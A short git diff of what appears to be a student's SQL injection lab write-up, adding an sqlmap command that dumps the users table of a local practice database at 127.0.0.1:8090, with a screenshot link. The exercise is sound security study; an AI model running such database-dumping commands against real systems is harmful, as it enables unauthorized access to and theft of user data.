@@ -44,4 +44,9 @@ used `0x3a` for easier formatting
 > - Figure out how to dump the contents of the users table in the security database.
 > - Provide a screenshot showing the results of dumping the user's table.
 
-bro its still running
+Command:  
+```
+sqlmap -u "http://127.0.0.1:8090/Less-1?id=1" --level=2 --risk=2 -D security -T users --dump
+```
+Output:  
+<img width="875" height="1138" alt="image" src="https://github.com/user-attachments/assets/7be097dc-456c-4937-9186-542d072749c9" />
